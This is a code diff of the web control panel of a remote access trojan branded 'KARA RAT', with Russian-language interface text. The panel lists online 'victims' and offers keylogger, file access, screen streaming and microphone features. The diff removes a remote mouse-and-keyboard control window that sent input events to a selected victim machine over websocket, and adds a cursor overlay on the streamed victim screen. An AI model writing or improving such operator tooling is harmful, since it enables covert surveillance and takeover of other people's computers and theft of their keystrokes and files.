@@ -115,13 +115,10 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="nav-link" onclick="location.reload()">Обновить</div>
   </div>
   <div class="top-toolbar" style="margin-left:auto; display:flex; align-items:center; gap:12px;">
-    
-    <!-- FPS и Онлайн сдвинуты вправо -->
     <span class="fps-counter" id="fpsDisplay" style="color:var(--green); font-weight:bold; font-family:var(--font-mono); font-size:11px;">-- FPS</span>
     <div class="stats" style="color:var(--gold); font-weight:bold; font-size:12px; display:flex; align-items:center; gap:6px; margin-left: 8px;">
       <span id="topVictimCount">0</span> <span style="color:var(--text-muted);font-weight:400;font-size:11px;">онлайн</span>
     </div>
-    
     <select class="top-dropdown" style="display:none;"><option id="headerUsername">-</option></select>
   </div>
 </div>
@@ -141,9 +138,6 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="side-item" onclick="openWindow('protect'); setSideActive(this)"><span>Защита</span></div>
     <div class="side-item" onclick="openWindow('files'); setSideActive(this)"><span>Файлы</span></div>
     <div class="side-item" onclick="openWindow('keylogger'); setSideActive(this)"><span>Кейлоггер</span></div>
-    
-    <!-- НОВЫЙ РАЗДЕЛ -->
-    <div class="side-item" onclick="openWindow('control'); setSideActive(this)"><span>Управление ПК</span></div>
 
     <div id="admin-section" style="display:none;">
       <div class="sidebar-title">Админ</div>
@@ -179,8 +173,8 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
         <div>НЕТ СИГНАЛА</div>
         <div style="font-size:11px; margin-top:8px;">ПК не выбран</div>
       </div>
-      <img id="screenImg" style="display:none;" alt="">
-      <canvas id="screenCanvas" style="display:none;"></canvas>
+      <canvas id="screenCanvas" style="display:none; max-width:100%; max-height:100%; object-fit:contain;"></canvas>
+      <img id="screenImg" style="display:none; max-width:100%; max-height:100%; object-fit:contain;" alt="">
     </div>
   </div>
 
@@ -197,20 +191,6 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
       Клик — подключиться к ПК<br>
       KARA RAT &copy; 2024
     </div>
-  </div>
-</div>
-
-<!-- CONTROL WINDOW (Управление ПК) -->
-<div class="win" id="win-control" style="display:none; width: 900px; height: 600px;">
-  <div class="titlebar"><span class="t-text" id="controlTarget">Управление ПК</span>
-    <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
-  </div>
-  <div class="win-body" style="padding:0; overflow:hidden; position:relative; background:#000; border-radius:0 0 12px 12px; display:flex; align-items:center; justify-content:center;">
-    <!-- Скрытый инпут для перехвата клавиатуры -->
-    <input type="text" id="hiddenKeyboardInput" style="position:absolute; top:0; left:0; width:1px; height:1px; opacity:0; pointer-events:none;" autocomplete="off">
-    
-    <canvas id="controlCanvas" style="display:none; width:100%; height:100%; object-fit:contain; cursor:crosshair;"></canvas>
-    <div id="controlNoSignal" style="position:absolute; top:50%; left:50%; transform:translate(-50%,-50%); color:var(--text-muted); font-family:var(--font-mono); text-align:center; font-size:12px;">ОЖИДАНИЕ СИГНАЛА...</div>
   </div>
 </div>
 
@@ -578,10 +558,6 @@ var selectedProcPid = null;
 var lastFrameTime = 0, frameCount = 0, currentFps = 0;
 window.__micNextTime = 0;
 
-var controlCanvas = null;
-var controlCtx = null;
-var controlActive = false;
-
 function bringToFront(win){ win.style.zIndex = ++zTop; }
 
 window.openWindow = function(name){
@@ -602,32 +578,8 @@ window.openWindow = function(name){
   if (name === 'admin_panel') loadAdminUsers();
   if (name === 'keys') loadKeys();
   if (name === 'forum') loadForum();
-  
-  if (name === 'control') {
-    controlCanvas = $('controlCanvas');
-    if (controlCanvas && !controlCtx) {
-      controlCtx = controlCanvas.getContext('2d');
-      initControlListeners();
-    }
-    if (currentClient) {
-      setText('controlTarget', 'Управление — ' + currentClient);
-      controlCanvas.style.display = 'block';
-      $('controlNoSignal').style.display = 'none';
-      controlActive = true;
-    } else {
-      setText('controlTarget', 'Управление ПК');
-      controlCanvas.style.display = 'none';
-      $('controlNoSignal').style.display = 'block';
-    }
-  } else {
-    controlActive = false;
-  }
 };
-window.closeWindow = function(name){ 
-  var win = $('win-' + name); 
-  if (win) win.style.display = 'none'; 
-  if (name === 'control') controlActive = false;
-};
+window.closeWindow = function(name){ var win = $('win-' + name); if (win) win.style.display = 'none'; };
 window.setSideActive = function(el){
   document.querySelectorAll('.sidebar-left .side-item').forEach(function(i){ i.classList.remove('active'); });
   if (el) el.classList.add('active');
@@ -798,16 +750,20 @@ function handleBin(ab){
           if (canvasEl.width !== bmp.width) { canvasEl.width = bmp.width; canvasEl.height = bmp.height; }
           var cctx = canvasEl.getContext('2d');
           cctx.drawImage(bmp, 0, 0);
+          
+          // РИСУЕМ КУРСОР
+          cctx.beginPath();
+          cctx.arc(cctx.canvas.width / 2, cctx.canvas.height / 2, 10, 0, 2 * Math.PI);
+          cctx.fillStyle = 'rgba(255, 0, 0, 0.5)';
+          cctx.fill();
+          cctx.strokeStyle = '#fff';
+          cctx.lineWidth = 2;
+          cctx.stroke();
+
           canvasEl.style.display = 'block';
           if (img) img.style.display = 'none';
           var ns = $('noSignal'); if (ns) ns.style.display = 'none';
         }
-        
-        if (controlActive && controlCanvas) {
-          if (controlCanvas.width !== bmp.width) { controlCanvas.width = bmp.width; controlCanvas.height = bmp.height; }
-          controlCtx.drawImage(bmp, 0, 0);
-        }
-        
         bmp.close();
       }).catch(function(){});
     } else {
@@ -1005,51 +961,6 @@ window.toggleVoice = async function(btn) {
   }
 };
 
-// --- УПРАВЛЕНИЕ МЫШЬЮ И КЛАВИАТУРОЙ ---
-function initControlListeners() {
-    controlCanvas.addEventListener('mousemove', function(e) {
-        if (!currentClient || !controlActive) return;
-        var rect = controlCanvas.getBoundingClientRect();
-        var x = Math.round((e.clientX - rect.left) / rect.width * controlCanvas.width);
-        var y = Math.round((e.clientY - rect.top) / rect.height * controlCanvas.height);
-        wsSend({ action: 'mouse', client_id: currentClient, mouse: { action: 'move', x: x, y: y } });
-    });
-
-    controlCanvas.addEventListener('mousedown', function(e) {
-        if (!currentClient || !controlActive) return;
-        e.preventDefault();
-        $('hiddenKeyboardInput').focus();
-        var rect = controlCanvas.getBoundingClientRect();
-        var x = Math.round((e.clientX - rect.left) / rect.width * controlCanvas.width);
-        var y = Math.round((e.clientY - rect.top) / rect.height * controlCanvas.height);
-        var btn = e.button === 2 ? 'right' : 'left';
-        wsSend({ action: 'mouse', client_id: currentClient, mouse: { action: 'click', x: x, y: y, button: btn } });
-    });
-
-    controlCanvas.addEventListener('contextmenu', function(e) { e.preventDefault(); });
-
-    controlCanvas.addEventListener('wheel', function(e) {
-        if (!currentClient || !controlActive) return;
-        e.preventDefault();
-        var scroll = e.deltaY > 0 ? -1 : 1;
-        wsSend({ action: 'mouse', client_id: currentClient, mouse: { action: 'scroll', button: scroll } });
-    }, { passive: false });
-
-    var hiddenInput = $('hiddenKeyboardInput');
-    hiddenInput.addEventListener('keydown', function(e) {
-        if (!currentClient || !controlActive) return;
-        e.preventDefault();
-        var keyMap = {
-            'Enter': 'enter', 'Backspace': 'backspace', 'Tab': 'tab', 'Escape': 'esc',
-            'ArrowUp': 'up', 'ArrowDown': 'down', 'ArrowLeft': 'left', 'ArrowRight': 'right',
-            'Delete': 'delete', ' ': 'space'
-        };
-        var key = keyMap[e.key] || e.key.toLowerCase();
-        wsSend({ action: 'keyboard', client_id: currentClient, keyboard: { key: key } });
-    });
-}
-// --------------------------------------
-
 function renderProcs(procs) {
   var tbody = $('procBody');
   if (!tbody) return;
@@ -1134,10 +1045,6 @@ window.selectClient = function(id, name){
   currentClient = id;
   setText('targetName', name || id);
   setText('comp_target', name || id);
-  
-  if (controlActive && controlCanvas) {
-      setText('controlTarget', 'Управление — ' + (name || id));
-  }
   
   var img = $('screenImg');
   if (img) { img.src = ''; img.style.display = 'none'; }
